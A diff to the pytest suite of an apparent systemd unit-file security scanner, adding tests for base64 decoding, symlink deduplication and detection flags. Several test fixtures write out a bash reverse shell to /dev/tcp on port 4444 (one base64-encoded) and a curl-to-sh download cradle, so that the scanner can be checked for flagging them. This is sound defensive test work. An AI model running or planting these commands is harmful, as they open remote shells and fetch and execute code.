@@ -18,10 +18,9 @@ from __future__ import annotations
 import os
 import tempfile
 
+from src.utils.linux_heuristics import decode_inline_base64 as extract_and_decode_base64
 from src.utils.linux_systemd import (
-    LinuxSystemdParser,
     analyze_systemd,
-    extract_and_decode_base64,
     extract_binary_and_script,
     parse_systemd_ini,
 )
@@ -376,22 +375,6 @@ def test_extract_and_decode_base64():
     assert res_none is None
 
 
-def test_class_interface_parse():
-    """Test LinuxSystemdParser.parse class method dispatch."""
-    with tempfile.TemporaryDirectory() as tmp_dir:
-        svc_path = os.path.join(tmp_dir, "test.service")
-        with open(svc_path, "w", encoding="utf-8") as f:
-            f.write("""[Service]
-ExecStart=/usr/bin/test
-""")
-        target = AnalysisTarget(
-            virtual_paths={"/etc/systemd/system/test.service": svc_path}
-        )
-        findings = LinuxSystemdParser.parse(target)
-        assert len(findings) == 1
-        assert findings[0].path == "/etc/systemd/system/test.service"
-
-
 def test_disk_image_filesystem_target():
     """Test scan using AnalysisTarget with a root filesystem directory."""
     with tempfile.TemporaryDirectory() as root_dir:
@@ -413,3 +396,117 @@ ExecStart=/usr/bin/fs_daemon
         assert findings[0].path == "/etc/systemd/system/fs-test.service"
         assert findings[0].category == "systemd_service"
         assert findings[0].risk_level == RiskLevel.INFO
+
+
+def test_piped_command_with_long_paths_not_flagged_as_base64(tmp_path):
+    """A piped ExecStart with long normal Unix paths must not trigger BASE64_PAYLOAD."""
+    svc = tmp_path / "logger.service"
+    svc.write_text(
+        "[Unit]\nDescription=Logger\n[Service]\n"
+        'ExecStart=/bin/sh -c "/usr/local/bin/myservice | /usr/bin/logger"\n',
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(
+        virtual_paths={"/etc/systemd/system/logger.service": str(svc)}
+    )
+    findings = analyze_systemd(target)
+    assert len(findings) == 1
+    assert "BASE64_PAYLOAD" not in findings[0].details["flags"]
+    assert "OBFUSCATED_COMMAND" not in findings[0].details["flags"]
+
+
+def test_usr_merge_and_wants_symlinks_deduplicated(tmp_path):
+    """Enabled units reachable via /usr/lib, /lib symlink, and .wants symlink emit once."""
+    usr_unit_dir = tmp_path / "usr" / "lib" / "systemd" / "system"
+    usr_unit_dir.mkdir(parents=True)
+    (usr_unit_dir / "ssh.service").write_text(
+        "[Unit]\nDescription=SSH\n[Service]\nExecStart=/usr/sbin/sshd\n",
+        encoding="utf-8",
+    )
+    # usr-merge: /lib -> /usr/lib
+    os.symlink("/usr/lib", str(tmp_path / "lib"))
+    # enabled symlink in /etc/systemd/system/multi-user.target.wants/
+    wants = tmp_path / "etc" / "systemd" / "system" / "multi-user.target.wants"
+    wants.mkdir(parents=True)
+    os.symlink("/lib/systemd/system/ssh.service", str(wants / "ssh.service"))
+
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_systemd(target)
+    assert len(findings) == 1
+
+
+def test_systemd_decoded_base64_reverse_shell_escalates(tmp_path):
+    """Base64-encoded reverse shells in systemd ExecStart must flag REVERSE_SHELL_PATTERN and CRITICAL."""
+    import base64
+
+    payload = base64.b64encode(b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1").decode()
+    svc = tmp_path / "evil.service"
+    svc.write_text(
+        f"[Unit]\n[Service]\nExecStart=/bin/sh -c \"echo '{payload}' | base64 -d | bash\"\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(
+        virtual_paths={"/etc/systemd/system/evil.service": str(svc)}
+    )
+    findings = analyze_systemd(target)
+    assert len(findings) == 1
+    assert findings[0].decoded_payload == "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
+    assert "REVERSE_SHELL_PATTERN" in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.CRITICAL
+
+
+def test_systemd_sh_dash_c_inline_code_and_raw_download_cradle(tmp_path):
+    """Inline sh -c shell code is not treated as a script path, and raw curl|sh flags DOWNLOAD_CRADLE."""
+    bin_path, script_path = extract_binary_and_script(
+        '/bin/sh -c \'if [ "$CONFIGURE_INTERFACES" != "no" ]; then /sbin/ifup -a; fi\''
+    )
+    assert bin_path == "/bin/sh"
+    assert script_path is None
+
+    svc = tmp_path / "dropper.service"
+    svc.write_text(
+        '[Unit]\n[Service]\nExecStart=/bin/sh -c "curl -fsSL http://10.0.0.1/x.sh | sh"\n',
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(
+        virtual_paths={"/etc/systemd/system/dropper.service": str(svc)}
+    )
+    findings = analyze_systemd(target)
+    assert len(findings) == 1
+    assert "DOWNLOAD_CRADLE" in findings[0].details["flags"]
+    assert findings[0].details.get("target_binary_path") == "/bin/sh"
+
+
+def test_systemd_multiple_exec_stop_and_benign_rm_tmp(tmp_path):
+    """Earlier ExecStop= lines are scanned and benign 'rm -f /tmp/app.sock' does not trigger temp execution."""
+    svc = tmp_path / "app.service"
+    svc.write_text(
+        "[Unit]\n[Service]\n"
+        "ExecStartPre=/bin/rm -f /tmp/app.sock\n"
+        "ExecStart=/usr/sbin/nginx\n"
+        "ExecReload=/usr/sbin/nginx -t\n"
+        "ExecReload=/bin/kill -HUP $MAINPID\n"
+        'ExecStop=/bin/sh -c "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"\n'
+        "ExecStop=/usr/sbin/nginx -s quit\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(virtual_paths={"/etc/systemd/system/app.service": str(svc)})
+    findings = analyze_systemd(target)
+    assert len(findings) == 1
+    assert "REVERSE_SHELL_PATTERN" in findings[0].details["flags"]
+    assert "EXEC_FROM_TMP_OR_DEV_SHM" not in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.CRITICAL
+
+    clean_svc = tmp_path / "clean.service"
+    clean_svc.write_text(
+        "[Unit]\n[Service]\n"
+        "ExecStartPre=/bin/rm -f /tmp/app.sock\n"
+        "ExecStart=/usr/sbin/nginx\n",
+        encoding="utf-8",
+    )
+    clean_target = AnalysisTarget(
+        virtual_paths={"/etc/systemd/system/clean.service": str(clean_svc)}
+    )
+    clean_findings = analyze_systemd(clean_target)
+    assert len(clean_findings) == 1
+    assert clean_findings[0].risk_level == RiskLevel.INFO
